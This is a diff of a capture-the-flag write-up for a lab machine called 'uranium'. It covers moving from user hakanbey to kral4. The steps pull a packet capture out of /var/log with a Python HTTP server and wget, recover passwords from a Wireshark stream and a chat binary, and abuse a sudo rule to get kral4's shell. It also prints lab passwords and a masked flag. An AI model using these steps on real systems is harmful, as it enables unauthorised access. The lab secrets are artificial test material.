@@ -247,29 +247,91 @@ thm{2aa50e58fa8224421***************e}
 *Figure 4: Establishing a reverse shell as `hakanbey`, stabilizing the TTY shell, and capturing `user_1.txt`.*
 
 
+# 3. Network Traffic Analysis & Lateral Movement (`hakanbey` ➔ `kral4`)
 
-## 3. Lateral Movement (`hakanbey` → `kral4`)
+### 1. Locating and Transferring Network Log Files
+After navigating to the `/var/log` directory on the target machine, a suspicious packet capture file (`hakanbey_network_log.pcap`) was discovered. To transfer this file to the local machine, Python’s built-in HTTP server was launched on the target machine:
 
-### PCAP Forensics
-1. Check `/var/log/` and locate `hakanbey_network_log.pcap`.
-2. Transfer the `.pcap` file to your local machine and inspect the TCP stream in Wireshark (or filter with `strings`/`tshark`) to extract the password for `hakanbey` and the `./chat_with_kral4` binary.
-3. Stabilize your access by logging in via SSH using `hakanbey`'s recovered password:
-   ```bash
-   ssh hakanbey@<MACHINE_IP>
-   ```
+```bash
+cd /var/log
+ls
+# The file 'hakanbey_network_log.pcap' appears in the output
 
-### Privilege Escalation to `kral4`
-1. Check `sudo` privileges for `hakanbey`:
-   ```bash
-   sudo -l
-   ```
-   *(Output shows `hakanbey` can run `/bin/bash` as `kral4`.)*
+python3 -m http.server 8000
+```
 
-2. Switch to user `kral4` and capture the second user flag:
-   ```bash
-   sudo -u kral4 /bin/bash -p
-   cat /home/kral4/user_2.txt
-   ```
+Subsequently, the `.pcap` file was downloaded from Kali Linux using the `wget` command:
+
+```bash
+wget http://uranium.thm
+```
+
+---
+
+### 2. Analyzing the TCP Stream in Wireshark
+Opening the downloaded `hakanbey_network_log.pcap` file in **Wireshark** and selecting **Follow -> TCP Stream** (`tcp.stream eq 0`) revealed the following plain-text conversation:
+
+```bash
+MBMD1vdpjg3kGv6SsIz56VNG
+Hi Kral4
+Hi bro
+I forget my password, do you know my password ?
+Yes, wait a sec I'll send you.
+Oh , yes yes I remember. No need anymore. Ty..
+Okay bro, take care !
+```
+
+* **Chat App Password:** `MBMD1vdpjg3kGv6SsIz56VNG`
+
+---
+
+### 3. Executing the Local Chat Binary (`chat_with_kral4`) and Retrieving the Password
+Running `ls -la` in the home directory (`~`) of the user `hakanbey` revealed an executable file named `chat_with_kral4`. Running the binary and providing the password obtained from Wireshark initiates an interactive chat with `kral4`:
+
+```bash
+ls -la
+./chat_with_kral4
+```
+
+**Chat Interaction:**
+```text
+PASSWORD :MBMD1vdpjg3kGv6SsIz56VNG
+kral4:hi hakanbey
+-> hi
+hakanbey:hi
+kral4:how are you?
+-> great
+hakanbey:great
+?
+-> good
+hakanbey:good
+kral4:what now? did you forgot your password again
+-> yes
+hakanbey:yes
+kral4:okay your password is Mys3cr3tp4sw0rD don't lose it PLEASE
+kral4:i have to go
+kral4 disconnected
+```
+
+* **User (`hakanbey`) Sudo Password:** `Mys3cr3tp4sw0rD`
+
+---
+
+### 4. Checking Sudo Permissions and Privilege Escalation (Lateral Movement) to the `kral4` User
+Using the retrieved password (`Mys3cr3tp4sw0rD`) to run the `sudo -l` command reveals that the user `hakanbey` can execute `/bin/bash` as the user `kral4` by providing the password. Next, the shell for the user `kral4` is successfully accessed using the command `sudo -u kral4 /bin/bash`:
+
+```bash
+sudo -l
+# [sudo] password for hakanbey: Mys3cr3tp4sw0rD
+# User hakanbey may run the following commands on uranium:
+#     (kral4) /bin/bash
+
+sudo -u kral4 /bin/bash
+id
+# uid=1001(kral4) gid=1001(kral4) groups=1001(kral4)
+whoami
+# kral4
+```
 
 ---
 
